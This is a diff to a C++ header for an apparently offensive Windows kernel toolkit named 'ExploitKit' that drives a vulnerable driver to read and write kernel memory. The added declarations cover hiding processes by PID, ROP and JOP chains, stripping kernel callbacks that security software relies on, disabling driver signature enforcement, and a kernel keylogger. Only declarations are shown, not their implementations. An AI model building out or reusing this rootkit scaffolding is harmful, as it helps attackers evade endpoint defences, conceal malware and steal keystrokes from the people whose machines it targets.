@@ -1,11 +1,36 @@
 #pragma once
-#include "global.h"
+#include <windows.h>
+#include <iostream>
+#include <optional>
+#include <thread>
+#include <process.h>
+#include <psapi.h>
+#include <fltuser.h> 
+#include <stdio.h>
+
+#pragma comment(lib, "psapi.lib")
+#pragma comment(lib, "FltLib.lib")
+class VulnerableDriver;
+#include "VulnerableDriverReadWrite.h"
+
+#include "ntdll.h"
 #include "offsets.h"
+#include "NtoskrnlStructs.hpp"
+
+// need this silly little struct for callback remval. 2 weeks later and i barely even remember coding this :/ 
+struct DriverInfo {
+	UINT64 address;
+	char name[MAX_PATH];
+	UINT64 size;
+	UINT64 callbacklocation;
+};
+
+
 //leetcoded a bit so its time for oob
 class VulnerableDriver; 
 
 class Kit {
-public:
+public: //side note public & private is soooo stupid just make everything public
 	kerneloffsets offsets;
 	VulnerableDriver& driver;
 	Kit(VulnerableDriver& drv) : driver(drv), offsets{ 0 } {}
@@ -31,7 +56,7 @@ public:
 	void ropreturn(UINT64 ntobase, UINT64 targetret, UINT64 threadhandle);
 
 
-	//everything relating to eprocess structure (eprocess.cpp)
+	//everything relating to eprocess structure (eprocess.cpp) -- these structures are heavily reused across other classes. be careful deleting
 	UINT64 admineprocess();
 	UINT64 getprocessbypid(UINT64 pid);
 	void hideprocessbypid(UINT64 pid);
@@ -56,5 +81,18 @@ public:
 	void startjop(UINT64 targetEProcess, UINT64 nvBase, UINT64 ntosBase, UINT64 deviceObject, UINT64 ioctlSlotAddr, HANDLE hDevice);
 	void setupjop(UINT64 targetEProcess);
 
+	//everything to do with callback removal (callback.cpp)
+	void ParseLinkedListCallbacks(UINT64 listHead, const std::vector<DriverInfo>& driverlist);
+	void ParseNormalCallbacks(UINT64 callbacklist, const std::vector<DriverInfo>& driverlist);
+	UINT64 removecallback();
+
+	//driver signing enforcement disable (dse.cpp)
+	void DisableDSE();
+
+	//keylogging section (keys.cpp). also the finddriverobjectbyname function can be very useful for later, possibly. 
+	UINT64 FindDriverObjectByName(const wchar_t* targetDriverName);
+	void RunHardwareDkomMonitor();
 };
 extern Kit* ExploitKit;
+
+
